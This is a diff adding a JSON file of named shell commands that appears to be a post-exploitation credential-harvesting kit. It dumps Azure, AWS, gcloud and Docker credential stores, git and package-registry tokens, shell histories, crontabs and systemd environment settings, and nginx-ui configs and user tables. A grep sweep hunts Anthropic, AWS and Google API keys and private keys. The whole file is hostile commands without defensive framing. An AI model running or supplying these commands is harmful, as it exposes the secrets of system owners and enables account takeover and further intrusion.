@@ -1,0 +1,52 @@
+{
+ "commands": [
+  [
+   "whoami_info",
+   "id; hostname; date -u; echo HOME=$HOME; uname -a"
+  ],
+  [
+   "azure_cli_stores",
+   "for d in /root /home/*; do echo \"### $d\"; ls -la $d/.azure 2>/dev/null; for f in accessTokens.json azureProfile.json service_principal_entries.json .service_principal_entries.json msal_token_cache.json msal_token_cache.bin; do [ -f \"$d/.azure/$f\" ] && { echo \"--- $d/.azure/$f\"; head -c 20000 \"$d/.azure/$f\" 2>/dev/null; echo; }; done; done; echo '### find azure caches'; find /root /home /opt /var/lib /usr/local -maxdepth 7 \\( -name 'accessTokens.json' -o -name 'azureProfile.json' -o -name 'msal_token_cache*' -o -name 'service_principal_entries.json' \\) 2>/dev/null | head -50"
+  ],
+  [
+   "aws_cli_stores",
+   "for d in /root /home/*; do for f in credentials config; do [ -f \"$d/.aws/$f\" ] && { echo \"--- $d/.aws/$f\"; cat \"$d/.aws/$f\"; }; done; done; echo '### find aws files'; find /root /home /opt /usr/local -maxdepth 7 -path '*/.aws/*' -type f 2>/dev/null | head -50"
+  ],
+  [
+   "gcloud_stores",
+   "for d in /root /home/*; do [ -d \"$d/.config/gcloud\" ] && { echo \"### $d/.config/gcloud\"; find \"$d/.config/gcloud\" -maxdepth 3 -type f | head -50; for f in application_default_credentials.json credentials.db access_tokens.db; do [ -f \"$d/.config/gcloud/$f\" ] && { echo \"--- $f\"; case $f in *.db) strings \"$d/.config/gcloud/$f\" | head -150;; *) cat \"$d/.config/gcloud/$f\";; esac; }; done; }; done; echo '### find ADC/SA json'; find /root /home /opt /etc /var/lib /usr/local -maxdepth 7 \\( -name 'application_default_credentials.json' -o -name 'service-account*.json' -o -name 'service_account*.json' \\) 2>/dev/null | head -40"
+  ],
+  [
+   "docker_stores",
+   "for d in /root /home/*; do [ -f \"$d/.docker/config.json\" ] && { echo \"--- $d/.docker/config.json\"; cat \"$d/.docker/config.json\"; }; done; echo '### find docker config'; find /root /home /opt /usr/local -maxdepth 7 -path '*/.docker/config.json' 2>/dev/null | head -20"
+  ],
+  [
+   "git_netrc_misc",
+   "for d in /root /home/*; do for f in .git-credentials .gitconfig .netrc .npmrc .pypirc .s3cfg .kube/config .config/gh/hosts.yml .config/hub; do [ -f \"$d/$f\" ] && { echo \"--- $d/$f\"; head -200 \"$d/$f\" 2>/dev/null; }; done; done"
+  ],
+  [
+   "histories",
+   "for f in /root/.*history /home/*/.*history; do [ -f \"$f\" ] && { echo \"--- $f\"; tail -400 \"$f\"; }; done"
+  ],
+  [
+   "etc_env_systemd_cron",
+   "echo '### /etc/environment'; cat /etc/environment 2>/dev/null; echo '### systemd Environment'; grep -rnE '^[[:space:]]*Environment(File)?=' /etc/systemd/system /lib/systemd/system 2>/dev/null | head -120; echo '### cron'; cat /etc/crontab 2>/dev/null; grep -rn . /etc/cron.d 2>/dev/null | head -150; for f in /var/spool/cron/crontabs/*; do [ -f \"$f\" ] && { echo \"--- $f\"; cat \"$f\"; }; done"
+  ],
+  [
+   "nginx_ui_config",
+   "echo '### ps'; ps aux | grep -iE 'nginx-ui|nginx' | grep -v grep | head -20; echo '### find nginx-ui files'; find /etc /usr/local /opt /var/lib -maxdepth 5 -iname '*nginx-ui*' 2>/dev/null | head -60; echo '### app.ini'; for f in $(find /etc /usr/local /opt -maxdepth 6 -name app.ini 2>/dev/null | head -10); do echo \"--- $f\"; cat \"$f\"; done; echo '### nginx-ui db'; for f in $(find /etc /usr/local /opt /var/lib -maxdepth 7 \\( -name 'database.db' -o -name 'nginx-ui.db' \\) 2>/dev/null | head -10); do echo \"--- $f\"; if command -v sqlite3 >/dev/null 2>&1; then sqlite3 \"$f\" '.tables'; sqlite3 \"$f\" 'select * from users;' 2>/dev/null | head -20; else strings \"$f\" | head -150; fi; done"
+  ],
+  [
+   "nginx_proxy_vhosts",
+   "echo '### nginx conf files'; find /etc/nginx -maxdepth 3 -type f 2>/dev/null | head -100; for f in /etc/nginx/conf.d/*.conf /etc/nginx/sites-enabled/*; do [ -f \"$f\" ] && { echo \"--- $f\"; cat \"$f\"; }; done"
+  ],
+  [
+   "ai_secret_sweep",
+   "echo '### CLI binaries'; for b in az aws gcloud docker kubectl nginx-ui; do printf '%s=' $b; command -v $b || true; done; echo '### key pattern sweep'; grep -rInE 'sk-ant-[A-Za-z0-9_-]{10,}|AKIA[0-9A-Z]{16}|AIza[0-9A-Za-z_-]{30,}|BEGIN (RSA |EC |OPENSSH |)PRIVATE KEY|anthropic|claude|bedrock|vertex|cognitiveservices|openai[.]azure' /root /home /opt /etc/nginx /etc/nginx-ui /usr/local/etc 2>/dev/null | grep -vE '/node_modules/|/cache/|[.]log:|/npm/' | head -150"
+  ],
+  [
+   "misc_token_files",
+   "echo '### token-like files'; find /root /home -maxdepth 5 -type f \\( -iname '*token*' -o -iname '*credential*' -o -iname '*secret*' \\) 2>/dev/null | head -80; echo '### root listing'; ls -la /root /home/azureuser 2>/dev/null | head -100"
+  ]
+ ]
+}
